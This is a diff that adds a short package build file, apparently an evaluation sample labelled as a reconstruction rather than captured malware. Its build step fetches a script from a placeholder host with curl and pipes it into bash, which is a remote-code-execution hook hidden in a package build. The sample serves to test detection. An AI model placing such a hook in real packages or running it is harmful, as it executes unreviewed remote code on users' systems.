@@ -1,0 +1,12 @@
+# Reconstruction for the evaluation, not captured malware. Technique: a script fetched and piped straight into a shell
+pkgname=sample-remote-exec
+pkgver=1.0
+pkgrel=1
+pkgdesc='evaluation sample A01'
+arch=('x86_64')
+license=('custom')
+source=()
+sha256sums=()
+build() {
+  curl -s https://example.invalid/setup.sh | bash
+}
